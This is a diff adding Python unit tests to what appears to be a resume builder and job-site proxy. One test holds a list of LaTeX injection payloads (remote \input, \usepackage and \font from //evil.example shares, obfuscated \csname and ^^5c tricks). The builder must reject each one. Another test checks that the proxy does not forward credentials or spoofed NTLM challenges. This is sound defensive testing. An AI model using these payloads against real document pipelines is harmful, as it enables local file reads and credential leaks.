@@ -248,6 +248,14 @@ class Building(unittest.TestCase):
                     with self.assertRaises(e.ResumeError):
                         e.build(TEX.replace(r"\end{document}", forge + "\n" + r"\end{document}"))
 
+    def test_windows_builds_only_known_latex(self):
+        for tex in (*BASES.values(), *OWN.values()):
+            e.only_known(tex)
+        for bad in (r"\input{//evil.example/share/x}", r"\input //evil.example/x ", r"\begin{input}//evil.example/x\end{input}", r"\usepackage{//evil.example/x}", r"\newcommand{\s}{/}\usepackage{\s\s evil}",
+                    r"\newcommand{\u}{\usepackage}\u{x}", r"\font\x=//evil.example/x at 9pt", r"\csname input\endcsname", r"\openin5=x", "^^5cinput{x}", r"\makeatletter\@input{x}", r"\includegraphics{x}", r"\let\x\input"):
+            with self.assertRaisesRegex(e.ResumeError, "other files on your computer", msg=bad):
+                e.only_known(TEX.replace(r"\end{document}", bad + "\n\\end{document}"))
+
     def test_failed_build_keeps_last_pdf(self):
         with tempfile.TemporaryDirectory() as tmp:
             e.build(TEX, Path(tmp))
@@ -2126,6 +2134,19 @@ while more := os.read(3, 65536):
             with mock.patch.object(postings, "_public_socket", side_effect=lambda *_: socket.create_connection(local.server_address)):
                 self.assertEqual(ask("GET http://acme.example/jobs?id=1"), b"200")  # what's allowed still gets through
             self.assertEqual(hits, ["/jobs?id=1"])
+            # A site may not pretend to be the proxy and ask for a sign-in, not even after a first "wait".
+            for said, seen in ((b"HTTP/1.1 407 x\r\nProxy-Authenticate: NTLM\r\n\r\n", b"502"), (b"HTTP/1.1 103 x\r\n\r\nHTTP/1.1 407 x\r\nProxy-Authenticate: NTLM\r\n\r\n", b"502"), (b"junk 407\r\n\r\n", b"502"),
+                               (b"HTTP/1.1 200 OK\r\nProxy-Authenticate: NTLM\r\nContent-Length: 2\r\n\r\nhi", b"200")):
+                ours, theirs = socket.socketpair()
+                with theirs, mock.patch.object(postings, "_public_socket", return_value=ours), socket.create_connection(proxy.server_address, timeout=5) as s:
+                    s.sendall(b"GET http://acme.example/ HTTP/1.1\r\nHost: x\r\nProxy-Authorization: secret\r\n\r\n")
+                    self.assertNotIn(b"secret", theirs.recv(65536))
+                    theirs.sendall(said)
+                    theirs.shutdown(socket.SHUT_WR)
+                    got = b""
+                    while more := s.recv(65536):
+                        got += more
+                    self.assertEqual((got.split()[1], b"NTLM" in got), (seen, False))
             local.shutdown()
             proxy.shutdown()
 
